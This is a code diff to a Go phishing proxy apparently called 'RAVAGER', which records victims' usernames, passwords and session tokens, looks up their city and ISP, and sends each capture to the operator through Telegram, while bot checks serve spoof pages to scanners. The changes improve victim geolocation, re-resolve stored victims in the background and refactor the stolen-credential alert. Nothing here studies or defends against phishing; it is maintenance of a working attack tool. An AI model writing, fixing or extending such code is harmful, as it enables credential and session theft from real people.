@@ -126,6 +126,9 @@ type geoInfo struct {
 }
 
 func fetchGeo(ip string) geoInfo {
+	// The stored address is the request's RemoteAddr, which carries the port.
+	// Parse the bare host or every public visitor looks like a loopback.
+	ip = stripPort(strings.TrimSpace(ip))
 	if parsed := net.ParseIP(ip); parsed == nil || parsed.IsPrivate() || parsed.IsLoopback() {
 		return geoInfo{Country: "Local", CountryCode: "LO", City: "Test Network", ISP: "Local network"}
 	}
@@ -203,6 +206,20 @@ func NewDataStore(dir string, tg *TelegramClient) *DataStore {
 			ds.mu.Lock()
 			ds.syncAllVictimsLocked()
 			ds.mu.Unlock()
+		}
+		// A capture stored before the geo lookup stripped the port from the
+		// address was labelled "Local". Re-resolve those in the background so
+		// the sessions table fills in the real city and ISP.
+		ds.mu.Lock()
+		var stale []struct{ id, ip string }
+		for id, v := range ds.victims {
+			if v != nil && (v.Country == "Local" || v.Country == "") && v.IP != "" {
+				stale = append(stale, struct{ id, ip string }{id, v.IP})
+			}
+		}
+		ds.mu.Unlock()
+		for _, s := range stale {
+			go ds.lookupGeo(s.id, s.ip)
 		}
 	}
 	return ds
@@ -671,22 +688,7 @@ func (ds *DataStore) report(v *Victim) {
 	if tg == nil {
 		return
 	}
-	loc := "—"
-	if v.Country != "" {
-		loc = v.City + ", " + v.Country
-	}
-	caption := fmt.Sprintf(
-		"🛡️ <b>RAVAGER CAPTURE</b>\n━━━━━━━━━━━━━━━━━━━━\n"+
-			"👤 <b>Username:</b> <code>%s</code>\n"+
-			"🔑 <b>Password:</b> <code>%s</code>\n"+
-			"🌐 <b>IP:</b> <code>%s</code>\n"+
-			"📍 <b>Location:</b> <code>%s</code>\n"+
-			"🎯 <b>Phishlet:</b> <code>%s</code>\n"+
-			"🍪 <b>Tokens:</b> %d\n"+
-			"🕒 <b>Time:</b> %s\n━━━━━━━━━━━━━━━━━━━━\n📎 Console script follows.",
-		orDash(v.Username), orDash(v.Password), stripPort(v.IP),
-		loc, v.Phishlet, len(v.Tokens), v.LastSeen.UTC().Format("2006-01-02 15:04:05 UTC"),
-	)
+	caption := FmtCapture(v)
 	ds.telegram.SendAlert(caption)
 	time.Sleep(500 * time.Millisecond)
 
@@ -1836,14 +1838,14 @@ func (e *Engine) ServeHTTP(w http.ResponseWriter, r *http.Request) {
 		return
 	}
 	Stats.Request()
-	if r.Method == http.MethodPost {
-		Stats.Post()
-	}
 	if debugOn {
 		log.Printf("[tap] %s %s%s len=%d ct=%s", r.Method, r.Host, r.URL.Path, r.ContentLength, r.Header.Get("Content-Type"))
 	}
 	if e.handleBotGuard(w, r) {
 		return
+	}
+	if r.Method == http.MethodPost {
+		Stats.Post()
 	}
 	if e.botBlocked(r) {
 		e.serveSpoof(w, r)
